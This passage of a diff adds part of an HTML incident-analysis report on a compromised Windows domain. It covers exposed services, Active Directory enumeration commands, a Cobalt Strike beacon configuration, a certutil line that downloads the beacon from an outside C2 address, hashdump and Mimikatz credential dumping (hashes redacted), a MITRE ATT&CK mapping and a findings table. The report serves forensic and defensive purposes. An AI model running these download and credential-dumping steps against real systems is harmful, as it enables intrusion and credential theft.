+CVE-2016-5636 (10.0)  CVE-2022-48565 (9.8)  CVE-2019-9636 (9.8)
+CVE-2019-10160 (9.8)   CVE-2018-1000802 (9.8) CVE-2017-1000158 (9.8)
+CVE-2016-9063 (9.8)    CVE-2017-0718 (9.8)    CVE-2007-4559 (9.8)
+            </div>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-18, E-19 | <strong>Impact:</strong> Code execution, data breach</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="high">
+            <div class="card-header">
+                <span class="card-title">Intel Active Management Technology (AMT) Exposure</span>
+                <span class="severity high">High</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                Intel AMT services exposed on ports 623 and 16992 provide out-of-band management capabilities independent of the host OS. 
+                If unauthenticated or weakly authenticated, this allows attackers to power cycle systems, access BIOS, and mount virtual media.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-14, E-16, E-20 | <strong>Impact:</strong> Out-of-band system compromise</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="high">
+            <div class="card-header">
+                <span class="card-title">PostgreSQL Database Exposed</span>
+                <span class="severity high">High</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                PostgreSQL service running on port 5432 without apparent network segmentation. Database exposure increases risk of 
+                unauthorized data access, modification, or extraction.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-13, E-14 | <strong>Impact:</strong> Data breach, unauthorized access</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="high">
+            <div class="card-header">
+                <span class="card-title">SMB Signing Not Required</span>
+                <span class="severity high">High</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                While SMB signing is enabled, the configuration allows connections without strict signing enforcement. 
+                Combined with exposed SMB ports (139/445), this creates conditions favorable for NTLM relay attacks.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-12, E-16 | <strong>Impact:</strong> NTLM relay, credential theft</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="high">
+            <div class="card-header">
+                <span class="card-title">Oracle J2EE Examples Exposed</span>
+                <span class="severity high">High</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                HTTP enumeration discovered exposed Oracle J2EE example applications at /j2ee/examples/servlets/ and /j2ee/examples/jsp/. 
+                Example code often contains known vulnerabilities and should never be exposed in production.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-20 | <strong>Impact:</strong> Information disclosure, potential RCE</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="medium">
+            <div class="card-header">
+                <span class="card-title">Guest Account Enabled</span>
+                <span class="severity medium">Medium</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                The built-in Guest account is enabled on the system. While this account has limited privileges by default, 
+                its presence increases attack surface and may be leveraged in privilege escalation chains.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-21 | <strong>Impact:</strong> Increased attack surface</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="medium">
+            <div class="card-header">
+                <span class="card-title">Nessus Scanner Exposed</span>
+                <span class="severity medium">Medium</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                Nessus vulnerability scanner XML-RPC interface detected on port 8834. While the interface returned 404 for unauthenticated requests, 
+                exposed security tools may reveal internal network topology and scanning schedules to attackers.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-15, E-19 | <strong>Impact:</strong> Information disclosure</p>
+        </div>
+
+        <div class="card vuln-card" data-severity="low">
+            <div class="card-header">
+                <span class="card-title">HTTP Cookie Security</span>
+                <span class="severity low">Low</span>
+            </div>
+            <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 0.75rem;">
+                HTTP cookies observed without HttpOnly flag set on the Werkzeug application. This increases risk of client-side 
+                session hijacking via XSS, though no stored XSS vulnerabilities were confirmed during testing.
+            </p>
+            <p style="color: var(--text-muted); font-size: 0.8rem;"><strong>Evidence:</strong> E-15, E-19 | <strong>Impact:</strong> Session hijacking (theoretical)</p>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(17)">
+                <img src="images/E-18.png" alt="E-18 Python CVEs" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-18</div>
+                    <div class="evidence-title">Figure 16 — Python 2.7.11 Vulnerabilities (Part 1)</div>
+                    <div class="evidence-desc">Nmap vulners script output showing critical and high CVEs in Python 2.7.11.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(18)">
+                <img src="images/E-19.png" alt="E-19 Python CVEs continued" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-19</div>
+                    <div class="evidence-title">Figure 17 — Python 2.7.11 Vulnerabilities (Part 2)</div>
+                    <div class="evidence-desc">Continued vulnerability listing and HTTP enumeration results.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(19)">
+            <img src="images/E-20.png" alt="E-20 Intel AMT Enumeration" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-20</div>
+                <div class="evidence-title">Figure 18 — Intel AMT HTTP Enumeration</div>
+                <div class="evidence-desc">http-enum script revealing /blog/, /wiki/, /wordpress/, /j2ee/examples/ paths on Intel AMT service.</div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- ACTIVE DIRECTORY -->
+<section class="section" id="active-directory">
+    <div class="section-header">
+        <div class="section-tag">11 / Active Directory</div>
+        <h2>Active Directory Enumeration</h2>
+        <p class="lead">Comprehensive reconnaissance of the delianguyun.local domain revealed enterprise-scale Active Directory infrastructure.</p>
+    </div>
+
+    <div class="dashboard-grid">
+        <div class="dash-card info">
+            <div class="value">50+</div>
+            <div class="label">AD Users</div>
+        </div>
+        <div class="dash-card info">
+            <div class="value">30+</div>
+            <div class="label">AD Computers</div>
+        </div>
+        <div class="dash-card info">
+            <div class="value">40+</div>
+            <div class="label">AD Groups</div>
+        </div>
+        <div class="dash-card info">
+            <div class="value">1</div>
+            <div class="label">Domain Controller</div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Domain Infrastructure</span>
+            <span class="severity critical">Fully Enumerated</span>
+        </div>
+        <div class="table-wrap">
+            <table>
+                <thead>
+                    <tr><th>Attribute</th><th>Value</th></tr>
+                </thead>
+                <tbody>
+                    <tr><td>Domain Name</td><td><code style="color: var(--accent-cyan);">delianguyun.local</code></td></tr>
+                    <tr><td>Domain Controller</td><td>dc.delianguyun.local (Windows Server 2016 Standard)</td></tr>
+                    <tr><td>Secondary DC</td><td>conn.delianguyun.local (Windows Server 2016 Standard)</td></tr>
+                    <tr><td>Application Server</td><td>app-server.delianguyun.local (Windows Server 2016 Standard)</td></tr>
+                    <tr><td>License Server</td><td>license-server.delianguyun.local (Windows Server 2016 Standard)</td></tr>
+                    <tr><td>Composer Server</td><td>composer.delianguyun.local (Windows Server 2016 Standard)</td></tr>
+                    <tr><td>Workstations</td><td>20+ Windows 10 LTSC endpoints (DLY-0 through DLY-11, etc.)</td></tr>
+                </tbody>
+            </table>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">PowerShell AD Enumeration Commands</span>
+            <span class="severity high">Executed Successfully</span>
+        </div>
+        <div class="code-block">
+<span class="cmd">Import-Module</span> ActiveDirectory
+<span class="cmd">Get-ADUser</span> <span class="arg">-Filter *</span> <span class="arg">-Properties</span> DisplayName, Title, Department, Enabled, LastLogonDate
+<span class="cmd">Get-ADGroup</span> <span class="arg">-Filter *</span> <span class="arg">-Properties</span> Description
+<span class="cmd">Get-ADComputer</span> <span class="arg">-Filter {Enabled -eq $true}</span> <span class="arg">-Properties</span> OperatingSystem, LastLogonDate
+<span class="cmd">Get-ADDomain</span> | <span class="cmd">Select-Object</span> Name, DNSRoot, DomainMode, Forest
+<span class="cmd">Get-GPO</span> <span class="arg">-All</span> | <span class="cmd">Select-Object</span> DisplayName, Id, Owner
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(23)">
+                <img src="images/E-24.png" alt="E-24 AD Users Part 1" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-24</div>
+                    <div class="evidence-title">Figure 19 — AD User Enumeration (Part 1)</div>
+                    <div class="evidence-desc">PowerShell script execution and initial user list output from Get-ADUser.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(24)">
+                <img src="images/E-25.png" alt="E-25 AD Users Part 2" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-25</div>
+                    <div class="evidence-title">Figure 20 — AD User Enumeration (Part 2)</div>
+                    <div class="evidence-desc">Extended user list showing enterprise accounts with Chinese naming conventions.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(25)">
+            <img src="images/E-26.png" alt="E-26 AD Groups" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-26</div>
+                <div class="evidence-title">Figure 21 — AD Group Enumeration</div>
+                <div class="evidence-desc">Complete listing of Active Directory groups including Domain Admins, Enterprise Admins, Schema Admins.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(26)">
+            <img src="images/E-27.png" alt="E-27 AD Computers" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-27</div>
+                <div class="evidence-title">Figure 22 — AD Computer Enumeration</div>
+                <div class="evidence-desc">Get-ADComputer output showing 30+ domain-joined systems across the enterprise.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(27)">
+            <img src="images/E-28.png" alt="E-28 AD Reports" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-28</div>
+                <div class="evidence-title">Figure 23 — AD Reports Export</div>
+                <div class="evidence-desc">CSV export files: ActiveComputers.csv, Computers.csv, DomainInfo.csv, Groups.csv, Users.csv.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(21)">
+                <img src="images/E-22.png" alt="E-22 File System" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-22</div>
+                    <div class="evidence-title">Figure 24 — File System Enumeration</div>
+                    <div class="evidence-desc">Directory listing of C:\, C:\Users, and Administrator profile contents.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(22)">
+                <img src="images/E-23.png" alt="E-23 Windows Directory" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-23</div>
+                    <div class="evidence-title">Figure 25 — Windows System Directory</div>
+                    <div class="evidence-desc">Enumeration of C:\Windows directory revealing system components and installed software.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- COBALT STRIKE -->
+<section class="section" id="cobalt-strike">
+    <div class="section-header">
+        <div class="section-tag">12 / Cobalt Strike</div>
+        <h2>Cobalt Strike — Post-Exploitation C2</h2>
+        <p class="lead">The attacker transitioned from manual tooling to professional-grade Command and Control infrastructure using Cobalt Strike.</p>
+    </div>
+
+    <div class="card" style="border: 1px solid var(--accent-cyan);">
+        <div class="card-header">
+            <span class="card-title">Beacon Configuration</span>
+            <span class="severity critical">Stageless x64</span>
+        </div>
+        <div class="two-col">
+            <div>
+                <table style="font-size: 0.85rem;">
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>Listener</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">VM Horizon</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>Payload</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">windows/beacon_http/reverse_http</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>C2 Host</strong></td><td style="border:none; padding:0.4rem 0; text-align:right; color: var(--accent-cyan);">169.58.82.229</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>C2 Port</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">80</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>Output</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">Windows EXE (Stageless)</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>Architecture</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">x64</td></tr>
+                    <tr><td style="border:none; padding:0.4rem 0;"><strong>HTTP Library</strong></td><td style="border:none; padding:0.4rem 0; text-align:right;">wininet</td></tr>
+                </table>
+            </div>
+            <div>
+                <p style="color: var(--text-secondary); font-size: 0.9rem; margin-bottom: 1rem;">
+                    The stageless beacon was configured to use the Windows-native wininet HTTP library, reducing detection footprint. 
+                    Communication occurs over standard HTTP port 80, blending with normal web traffic.
+                </p>
+                <div class="code-block" style="font-size: 0.8rem;">
+<span class="comment"># Beacon deployed to public directory</span>
+<span class="cmd">certutil -urlcache -f</span> `
+  http://169.58.82.229:8080/beacon_x64.exe `
+  C:\Users\Public\beacon_x64.exe
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(28)">
+                <img src="images/E-29.png" alt="E-29 Cobalt Strike Config" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-29</div>
+                    <div class="evidence-title">Figure 26 — Cobalt Strike Payload Generator</div>
+                    <div class="evidence-desc">Windows Executable (Stageless) configuration for VM Horizon listener.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(29)">
+                <img src="images/E-30.png" alt="E-30 Beacon Deployment" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-30</div>
+                    <div class="evidence-title">Figure 27 — Beacon Deployment & Execution</div>
+                    <div class="evidence-desc">certutil download, registry modification, and beacon execution commands.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Process Analysis — Beacon Execution</span>
+            <span class="severity critical">NT AUTHORITY\SYSTEM</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The beacon process (beacon_x64.exe) executed with PID 4320 under the NT AUTHORITY\SYSTEM account. 
+            Process injection and token impersonation capabilities provide full control over the compromised host.
+        </p>
+        <div class="code-block">
+PID    PPID   Name                User
+----   ----   ----                ----
+4320   10172  beacon_x64.exe      NT AUTHORITY\SYSTEM
+        </div>
+    </div>
+
+    <div class="two-col">
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(30)">
+                <img src="images/E-31.png" alt="E-31 Process List" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-31</div>
+                    <div class="evidence-title">Figure 28 — Cobalt Strike Process List</div>
+                    <div class="evidence-desc">Beacon process running as SYSTEM alongside other system processes.</div>
+                </div>
+            </div>
+        </div>
+        <div class="evidence-block">
+            <div class="evidence-figure" onclick="openLightbox(31)">
+                <img src="images/E-32.png" alt="E-32 Detailed Processes" loading="lazy">
+                <div class="evidence-caption">
+                    <div class="evidence-id">Evidence ID: E-32</div>
+                    <div class="evidence-title">Figure 29 — Detailed Process Enumeration</div>
+                    <div class="evidence-desc">Comprehensive process listing showing beacon PID 4320 and system services.</div>
+                </div>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- CREDENTIAL ACCESS -->
+<section class="section" id="credential-access">
+    <div class="section-header">
+        <div class="section-tag">13 / Credential Access</div>
+        <h2>Credential Dumping & Hash Extraction</h2>
+        <p class="lead">The attacker successfully extracted password hashes from the Security Account Manager (SAM) and LSASS memory using built-in Cobalt Strike capabilities.</p>
+    </div>
+
+    <div class="card" style="border: 1px solid var(--critical);">
+        <div class="card-header">
+            <span class="card-title">Hashdump — SAM Database</span>
+            <span class="severity critical">All Local Accounts</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The <code style="color: var(--accent-cyan);">hashdump</code> command was executed via the Cobalt Strike beacon, 
+            extracting NTLM password hashes for all local user accounts from the SAM registry hive.
+        </p>
+        <div class="code-block">
+<span class="cmd">beacon&gt;</span> hashdump
+[*] host called home, sent: 356937 bytes
+
+<span class="comment"># Format: username:RID:LM_HASH:NT_HASH</span>
+admin:1001:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+ali:1003:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+Guest:501:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+omar4:1007:aad3b435b51404eeaad3b435b51404ee:[HASH_REDACTED]
+        </div>
+        <p style="color: var(--text-muted); font-size: 0.85rem; margin-top: 1rem;">
+            <strong>Note:</strong> All hashes display empty LM hashes (aad3b435b51404eeaad3b435b51404ee), indicating NTLM-only authentication. 
+            The NT hashes have been redacted in this report for security.
+        </p>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Mimikatz — LSASS Memory Dump</span>
+            <span class="severity critical">sekurlsa::logonpasswords</span>
+        </div>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            Mimikatz was executed through the beacon to dump credentials from LSASS memory. The <code style="color: var(--accent-cyan);">logonpasswords</code> 
+            command extracts plaintext passwords, NTLM hashes, and Kerberos tickets from active logon sessions.
+        </p>
+        <div class="code-block">
+<span class="cmd">beacon&gt;</span> logonpasswords
+[*] Tasked beacon to run mimikatz's sekurlsa::logonpasswords command
+[*] host called home, sent: 356937 bytes
+        </div>
+    </div>
+
+    <div class="evidence-block">
+        <div class="evidence-figure" onclick="openLightbox(32)">
+            <img src="images/E-33.png" alt="E-33 Credential Dumping" loading="lazy">
+            <div class="evidence-caption">
+                <div class="evidence-id">Evidence ID: E-33</div>
+                <div class="evidence-title">Figure 30 — Credential Dumping Evidence</div>
+                <div class="evidence-desc">hashdump and Mimikatz logonpasswords execution showing NTLM hash extraction for all accounts.</div>
+            </div>
+        </div>
+    </div>
+
+    <div class="card">
+        <div class="card-header">
+            <span class="card-title">Security Impact Assessment</span>
+            <span class="severity critical">Domain-Wide Compromise</span>
+        </div>
+        <div class="three-col">
+            <div>
+                <h4 style="color: var(--critical); margin-bottom: 0.5rem;">Pass-the-Hash</h4>
+                <p style="color: var(--text-secondary); font-size: 0.85rem;">Extracted NTLM hashes enable authentication to any domain resource without knowing plaintext passwords.</p>
+            </div>
+            <div>
+                <h4 style="color: var(--high); margin-bottom: 0.5rem;">Credential Reuse</h4>
+                <p style="color: var(--text-secondary); font-size: 0.85rem;">If passwords are reused across services, the attacker gains access to email, VPN, and cloud resources.</p>
+            </div>
+            <div>
+                <h4 style="color: var(--medium); margin-bottom: 0.5rem;">Golden Ticket Risk</h4>
+                <p style="color: var(--text-secondary); font-size: 0.85rem;">With domain compromise, the attacker could generate Kerberos Golden Tickets for persistent domain access.</p>
+            </div>
+        </div>
+    </div>
+</section>
+
+<!-- MITRE ATT&CK -->
+<section class="section" id="mitre-attack">
+    <div class="section-header">
+        <div class="section-tag">14 / MITRE ATT&CK</div>
+        <h2>MITRE ATT&CK Mapping</h2>
+        <p class="lead">Observed adversary behaviors mapped to the MITRE ATT&CK framework v14.</p>
+    </div>
+
+    <div class="table-wrap">
+        <table>
+            <thead>
+                <tr>
+                    <th>Tactic</th>
+                    <th>Technique ID</th>
+                    <th>Technique Name</th>
+                    <th>Evidence</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td>Initial Access</td>
+                    <td><code style="color: var(--accent-cyan);">T1190</code></td>
+                    <td>Exploit Public-Facing Application</td>
+                    <td>E-01, E-02</td>
+                </tr>
+                <tr>
+                    <td>Execution</td>
+                    <td><code style="color: var(--accent-cyan);">T1059</code></td>
+                    <td>Command and Scripting Interpreter</td>
+                    <td>E-03, E-30</td>
+                </tr>
+                <tr>
+                    <td>Persistence</td>
+                    <td><code style="color: var(--accent-cyan);">T1136.001</code></td>
+                    <td>Create Account: Local Account</td>
+                    <td>E-03, E-05, E-21</td>
+                </tr>
+                <tr>
+                    <td>Defense Evasion</td>
+                    <td><code style="color: var(--accent-cyan);">T1572</code></td>
+                    <td>Protocol Tunneling</td>
+                    <td>E-06, E-07, E-08</td>
+                </tr>
+                <tr>
+                    <td>Defense Evasion</td>
+                    <td><code style="color: var(--accent-cyan);">T1548.002</code></td>
+                    <td>Bypass User Account Control</td>
+                    <td>E-30</td>
+                </tr>
+                <tr>
+                    <td>Credential Access</td>
+                    <td><code style="color: var(--accent-cyan);">T1003.001</code></td>
+                    <td>OS Credential Dumping: LSASS Memory</td>
+                    <td>E-33</td>
+                </tr>
+                <tr>
+                    <td>Credential Access</td>
+                    <td><code style="color: var(--accent-cyan);">T1003.002</code></td>
+                    <td>OS Credential Dumping: SAM</td>
+                    <td>E-33</td>
+                </tr>
+                <tr>
+                    <td>Discovery</td>
+                    <td><code style="color: var(--accent-cyan);">T1046</code></td>
+                    <td>Network Service Discovery</td>
+                    <td>E-12, E-13, E-14, E-15</td>
+                </tr>
+                <tr>
+                    <td>Discovery</td>
+                    <td><code style="color: var(--accent-cyan);">T1087.001</code></td>
+                    <td>Account Discovery: Local Account</td>
+                    <td>E-21</td>
+                </tr>
+                <tr>
+                    <td>Discovery</td>
+                    <td><code style="color: var(--accent-cyan);">T1087.002</code></td>
+                    <td>Account Discovery: Domain Account</td>
+                    <td>E-24, E-25</td>
+                </tr>
+                <tr>
+                    <td>Discovery</td>
+                    <td><code style="color: var(--accent-cyan);">T1069.002</code></td>
+                    <td>Permission Groups Discovery: Domain Groups</td>
+                    <td>E-26</td>
+                </tr>
+                <tr>
+                    <td>Discovery</td>
+                    <td><code style="color: var(--accent-cyan);">T1018</code></td>
+                    <td>Remote System Discovery</td>
+                    <td>E-27</td>
+                </tr>
+                <tr>
+                    <td>Lateral Movement</td>
+                    <td><code style="color: var(--accent-cyan);">T1021.001</code></td>
+                    <td>Remote Services: RDP</td>
+                    <td>E-10, E-11</td>
+                </tr>
+                <tr>
+                    <td>Command and Control</td>
+                    <td><code style="color: var(--accent-cyan);">T1071.001</code></td>
+                    <td>Application Layer Protocol: Web Protocols</td>
+                    <td>E-29, E-31</td>
+                </tr>
+                <tr>
+                    <td>Exfiltration</td>
+                    <td><code style="color: var(--accent-cyan);">T1041</code></td>
+                    <td>Exfiltration Over C2 Channel</td>
+                    <td>E-28, E-33</td>
+                </tr>
+            </tbody>
+        </table>
+    </div>
+</section>
+
+<!-- RISK ASSESSMENT -->
+<section class="section" id="risk-assessment">
+    <div class="section-header">
+        <div class="section-tag">15 / Risk Assessment</div>
+        <h2>Risk Matrix</h2>
+        <p class="lead">Likelihood vs. Impact assessment for confirmed findings.</p>
+    </div>
+
+    <div class="risk-matrix">
+        <div class="risk-cell header"></div>
+        <div class="risk-cell header">Low</div>
+        <div class="risk-cell header">Medium</div>
+        <div class="risk-cell header">High</div>
+        <div class="risk-cell header">Critical</div>
+
+        <div class="risk-cell label">Almost Certain</div>
+        <div class="risk-cell high-cell">SMB Exposure</div>
+        <div class="risk-cell high-cell">Intel AMT</div>
+        <div class="risk-cell critical-cell">Log4Shell</div>
+        <div class="risk-cell critical-cell">Cobalt Strike</div>
+
+        <div class="risk-cell label">Likely</div>
+        <div class="risk-cell medium-cell">Guest Acct</div>
+        <div class="risk-cell high-cell">Python CVEs</div>
+        <div class="risk-cell critical-cell">AD Compromise</div>
+        <div class="risk-cell critical-cell">Credential Dump</div>
+
+        <div class="risk-cell label">Possible</div>
+        <div class="risk-cell low-cell">Cookie Flags</div>
+        <div class="risk-cell medium-cell">Nessus Exposed</div>
+        <div class="risk-cell high-cell">J2EE Examples</div>
+        <div class="risk-cell high-cell">PostgreSQL</div>
+
+        <div class="risk-cell label">Rare</div>
+        <div class="risk-cell low-cell">-</div>
+        <div class="risk-cell low-cell">-</div>
+        <div class="risk-cell medium-cell">-</div>
+        <div class="risk-cell medium-cell">-</div>
+    </div>
+
+    <div class="card mt-3">
+        <div class="card-header">
+            <span class="card-title">Overall Risk Score</span>
+            <span class="severity critical">CRITICAL</span>
+        </div>
+        <p style="color: var(--text-secondary);">
+            Based on the evidence, the target environment presents a <strong style="color: var(--text-primary);">Critical</strong> risk level. 
+            The combination of unpatched remote code execution vulnerabilities, exposed management interfaces, weak credential security, 
+            and confirmed advanced persistent threat (Cobalt Strike) deployment indicates that the organization has suffered a complete 
+            security breach requiring immediate incident response.
+        </p>
+    </div>
+</section>
+
+<!-- FINDINGS TABLE -->
+<section class="section" id="findings-table">
+    <div class="section-header">
+        <div class="section-tag">16 / Findings Summary</div>
+        <h2>Consolidated Findings</h2>
+    </div>
+
+    <div class="table-wrap">
+        <table>
+            <thead>
+                <tr>
+                    <th>ID</th>
+                    <th>Finding</th>
+                    <th>Severity</th>
+                    <th>Evidence</th>
+                    <th>Status</th>
+                </tr>
+            </thead>
+            <tbody>
+                <tr>
+                    <td>F-001</td>
+                    <td>Log4Shell RCE (CVE-2021-44228)</td>
+                    <td><span class="severity critical">Critical</span></td>
+                    <td>E-01, E-02</td>
+                    <td><span style="color: var(--critical);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-002</td>
+                    <td>Cobalt Strike Beacon Deployed</td>
+                    <td><span class="severity critical">Critical</span></td>
+                    <td>E-29, E-30, E-31</td>
+                    <td><span style="color: var(--critical);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-003</td>
+                    <td>NTLM Hashes Extracted</td>
+                    <td><span class="severity critical">Critical</span></td>
+                    <td>E-33</td>
+                    <td><span style="color: var(--critical);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-004</td>
+                    <td>Full AD Enumeration Completed</td>
+                    <td><span class="severity critical">Critical</span></td>
+                    <td>E-24..E-28</td>
+                    <td><span style="color: var(--critical);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-005</td>
+                    <td>Python 2.7.11 EOL + 30+ CVEs</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-18, E-19</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-006</td>
+                    <td>Unauthorized Local Admin (ali)</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-03, E-05, E-21</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-007</td>
+                    <td>Unauthorized Account (omar4)</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-21</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-008</td>
+                    <td>Intel AMT Exposed (OOB Management)</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-14, E-16, E-20</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-009</td>
+                    <td>PostgreSQL Exposed</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-13, E-14</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-010</td>
+                    <td>Registry UAC Bypass (LocalAccountTokenFilterPolicy)</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-30</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-011</td>
+                    <td>Oracle J2EE Examples Exposed</td>
+                    <td><span class="severity high">High</span></td>
+                    <td>E-20</td>
+                    <td><span style="color: var(--high);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-012</td>
+                    <td>Guest Account Enabled</td>
+                    <td><span class="severity medium">Medium</span></td>
+                    <td>E-21</td>
+                    <td><span style="color: var(--medium);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-013</td>
+                    <td>Nessus Scanner Exposed</td>
+                    <td><span class="severity medium">Medium</span></td>
+                    <td>E-15, E-19</td>
+                    <td><span style="color: var(--medium);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-014</td>
+                    <td>SMB Signing Not Strictly Enforced</td>
+                    <td><span class="severity medium">Medium</span></td>
+                    <td>E-12, E-16</td>
+                    <td><span style="color: var(--medium);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-015</td>
+                    <td>HTTP Cookie Missing HttpOnly</td>
+                    <td><span class="severity low">Low</span></td>
+                    <td>E-15, E-19</td>
+                    <td><span style="color: var(--low);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-016</td>
+                    <td>RDP Without SSL/TLS Enforcement</td>
+                    <td><span class="severity low">Low</span></td>
+                    <td>E-10</td>
+                    <td><span style="color: var(--low);">Open</span></td>
+                </tr>
+                <tr>
+                    <td>F-017</td>
+                    <td>Legacy .rnd File in System Root</td>
+                    <td><span class="severity low">Low</span></td>
